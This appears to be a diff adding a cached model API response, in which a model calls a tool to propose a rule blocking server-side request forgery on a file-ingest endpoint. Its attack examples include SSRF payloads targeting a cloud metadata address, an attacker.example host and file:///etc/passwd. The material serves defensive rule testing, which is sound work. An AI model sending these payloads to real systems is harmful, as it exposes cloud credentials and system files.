@@ -1,0 +1,114 @@
+{
+ "request_sha256": "b4826b69bbca042d7656ef4dc361a4b7cff430ce62e41f48b5f8799d61b4aef7",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "target": "/api/v1/ingest/file",
+           "body": "{\"Value\": \"./data/document.pdf\"}"
+          },
+          {
+           "body": "{\"Value\": \"documents/report.txt\"}",
+           "target": "/api/v1/ingest/file",
+           "method": "POST",
+           "content_type": "application/json"
+          }
+         ],
+         "rules": [
+          {
+           "rationale": "Block SSRF via Value argument by denying absolute URLs and URI schemes, allowing only relative/local paths.",
+           "conditions": [
+            {
+             "operator": "rx",
+             "value": "^(?:[a-z][a-z0-9+.-]*:|//)",
+             "target": "ARGS:Value"
+            }
+           ],
+           "path": "/api/v1/ingest",
+           "path_match": "route",
+           "methods": [
+            "POST"
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "body": "{\"Value\": \"http://169.254.169.254/latest/meta-data/\"}",
+           "method": "POST",
+           "target": "/api/v1/ingest/file"
+          },
+          {
+           "content_type": "application/json",
+           "target": "/api/v1/ingest/file",
+           "body": "{\"Value\": \"http://attacker.example/malicious.pdf\"}",
+           "method": "POST"
+          },
+          {
+           "body": "{\"Value\": \"file:///etc/passwd\"}",
+           "content_type": "application/json",
+           "method": "POST",
+           "target": "/api/v1/ingest/file"
+          }
+         ],
+         "spec": {
+          "attacker_inputs": "POST /api/v1/ingest/file with JSON body containing Value set to absolute URL or scheme.",
+          "input_locations": [
+           "json_body"
+          ],
+          "invariant": "The application must only accept local/relative paths in URI loader and not absolute URLs or remote URIs.",
+          "surface_scope": "shared_prefix",
+          "legitimate_traffic": "Legitimate users providing local relative paths.",
+          "methods": [
+           "POST"
+          ],
+          "capability": "Perform Server-Side Request Forgery via arbitrary absolute URLs.",
+          "vuln_class": "ssrf"
+         }
+        },
+        "id": "call_15745483846060246177"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 8218,
+   "candidatesTokenCount": 500,
+   "totalTokenCount": 9257,
+   "cachedContentTokenCount": 4066,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 8218
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 4066
+    }
+   ],
+   "thoughtsTokenCount": 539,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "MpsSa532OaS-vdIPx-q66Qk"
+ }
+}
